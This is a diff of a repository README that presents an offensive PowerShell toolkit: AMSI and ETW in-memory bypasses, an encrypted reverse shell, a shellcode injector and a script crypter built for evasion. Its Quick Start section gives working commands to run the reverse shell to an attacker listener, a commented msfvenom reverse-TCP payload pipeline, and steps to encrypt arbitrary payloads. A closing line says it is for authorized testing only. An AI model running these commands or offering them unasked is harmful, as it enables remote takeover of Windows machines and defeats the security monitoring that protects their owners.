@@ -1,20 +1,61 @@
-# Poweshell-obfuscation Paylods
-Powershell Reverse Shell scripts encrypted codes
+# PowerShell Obfuscation Toolkit
 
-Title: PowerShell Script Collection for Educational and Authorized Use Only
+Offensive PowerShell scripts with AMSI/ETW bypass and string obfuscation for authorized security testing.
 
-Description:
-This repository contains a collection of PowerShell scripts that are intended for educational and authorized security testing purposes only. These scripts demonstrate various concepts and techniques related to PowerShell scripting, encryption, and network communication.
+## Scripts
 
-IMPORTANT: These scripts may have the potential to be used for malicious activities if not used responsibly and ethically. DO NOT use them for any unauthorized, illegal, or harmful purposes. Unauthorized use of these scripts can have serious legal consequences.
+| Script | Purpose |
+|--------|---------|
+| `Invoke-Stealth.ps1` | AMSI + ETW bypass — patches `AmsiScanBuffer` and `EtwEventWrite` in memory. All strings XOR-decoded at runtime. |
+| `Invoke-Connect.ps1` | Encrypted reverse shell with XOR command channel, auto-reconnect, and integrated bypass. |
+| `Invoke-Load.ps1` | x64 shellcode injector — `VirtualAlloc` + `CreateThread` + `WaitForSingleObject` with XOR-decoded shellcode. |
+| `New-Crypt.ps1` | Script crypter — wraps any `.ps1` in AES-256+XOR encryption with self-decrypting AMSI bypass wrapper. |
+| `Start-Listener.py` | Python listener for `Invoke-Connect` — handles XOR+Base64 encrypted I/O. |
 
-Usage Policy:
+## Quick Start
 
-Only use these scripts on systems and networks you own or have explicit permission to test.
-Never use these scripts to gain unauthorized access to systems or networks.
-Always obtain proper authorization before performing any security testing.
-Do not use these scripts on systems or networks that you do not have permission to test.
+### Reverse Shell
 
+**Attacker (Kali):**
+```bash
+python3 Start-Listener.py -p 4444 -k 0xAA
+```
 
-Disclaimer:
-The author(s) of this repository are not responsible for any misuse, damage, or illegal activities related to these scripts. By using these scripts, you agree to take full responsibility for your actions and comply with all applicable laws and regulations.
+**Target (Windows PowerShell):**
+```powershell
+. .\Invoke-Stealth.ps1
+. .\Invoke-Connect.ps1
+Invoke-Connect -IP 192.168.1.100 -Port 4444 -Key 0xAA
+```
+
+### Shellcode Injection
+
+```powershell
+# Generate XOR-encoded shellcode (on Kali):
+# msfvenom -p windows/x64/shell_reverse_tcp LHOST=192.168.1.100 LPORT=4444 -f raw | \
+#   python3 -c "import sys,base64; raw=sys.stdin.buffer.read(); print(base64.b64encode(bytes(b^0xAA for b in raw)).decode())"
+
+. .\Invoke-Load.ps1
+Invoke-Load -Bytes "<base64-xor-shellcode>" -XorKey 0xAA
+```
+
+### Encrypt Any Script
+
+```powershell
+. .\New-Crypt.ps1
+New-Crypt -InputFile .\payload.ps1 -OutputFile .\payload_enc.ps1
+# Output has: random var names + AMSI bypass + AES+XOR decryption stub
+```
+
+## Evasion Techniques
+
+- **AMSI bypass**: Patches `AmsiScanBuffer` to return `E_INVALIDARG` + sets `amsiInitFailed` as fallback
+- **ETW bypass**: Patches `EtwEventWrite` to return `STATUS_SUCCESS` (drops telemetry)
+- **String obfuscation**: All sensitive strings (type names, API names) are XOR-encoded byte arrays decoded at runtime
+- **Random names**: Add-Type namespaces, class names, and wrapper variables are randomized per execution
+- **Encrypted channel**: Reverse shell I/O is XOR + Base64 encoded
+- **Layered encryption**: Crypter uses AES-256-CBC + XOR with random keys
+
+## Disclaimer
+
+For authorized security testing, red team engagements, and educational purposes only.
